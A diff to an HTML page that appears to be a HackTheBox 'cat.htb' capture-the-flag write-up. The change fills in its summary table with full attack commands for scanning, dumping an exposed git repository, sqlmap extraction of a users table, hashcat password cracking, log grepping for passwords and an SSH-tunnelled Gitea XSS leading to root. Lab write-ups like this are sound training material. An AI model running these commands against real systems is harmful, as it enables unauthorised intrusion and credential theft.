@@ -1419,11 +1419,11 @@ p a,li a,td a{overflow-wrap:anywhere;word-break:break-word}
       <h2>6. Summary of key commands &amp; steps</h2>
       <div class="draft-content">
 <table class="sv-table"><thead><tr><th>Phase</th><th>Command / technique</th><th>Outcome</th></tr></thead><tbody>
-<tr><td>Port &amp; Web Scan</td><td><code>nmap -A ..., feroxbuster on http://cat.htb/</code></td><td>Found /uploads and exposed /.git/</td></tr>
-<tr><td>Repo Extraction</td><td><code>git-dumper + GitTools extractor.sh</code></td><td>Recovered app source code for audit</td></tr>
-<tr><td>SQLi &amp; Cracking</td><td><code>sqlmap -r sqli-request --dbms=sqlite ... + hashcat -m 0</code></td><td>Dumped users table &amp; cracked rosa password</td></tr>
+<tr><td>Port &amp; Web Scan</td><td><code>nmap -A &lt;TARGET_IP&gt; -vvv -p- -oA scans/full_scan</code><br><code>feroxbuster -u http://cat.htb/ -w /usr/share/seclists/Discovery/Web-Content/common.txt -t 16</code></td><td>Found /uploads and exposed /.git/</td></tr>
+<tr><td>Repo Extraction</td><td><code>git-dumper http://cat.htb/.git/ loot/git-dumped/</code><br><code>/path/to/GitTools/Extractor/extractor.sh loot/git-dumped/ loot/file_dump_git</code></td><td>Recovered app source code for audit</td></tr>
+<tr><td>SQLi &amp; Cracking</td><td><code>sqlmap -r sqli-request --dbms=sqlite --batch -T users --dump</code><br><code>hashcat loot/hashes_sqli /usr/share/wordlists/rockyou.txt -m 0 --username</code></td><td>Dumped users table &amp; cracked rosa password</td></tr>
 <tr><td>Log Enumeration</td><td><code>grep "password" -ri /var/log (adm group)</code></td><td>Found cleartext password reused by axel</td></tr>
-<tr><td>Gitea XSS &amp; root</td><td><code>ssh -L 1337:localhost:3000 + Gitea XSS + sendmail</code></td><td>Exfiltrated index.php &amp; escalated to root</td></tr>
+<tr><td>Gitea XSS &amp; root</td><td><code>ssh -L 1337:localhost:3000 rosa@cat.htb</code><br><code>sendmail jobert@cat.htb &lt; /tmp/mail</code></td><td>Exfiltrated index.php &amp; escalated to root</td></tr>
 </tbody></table>
       </div>
     </section>
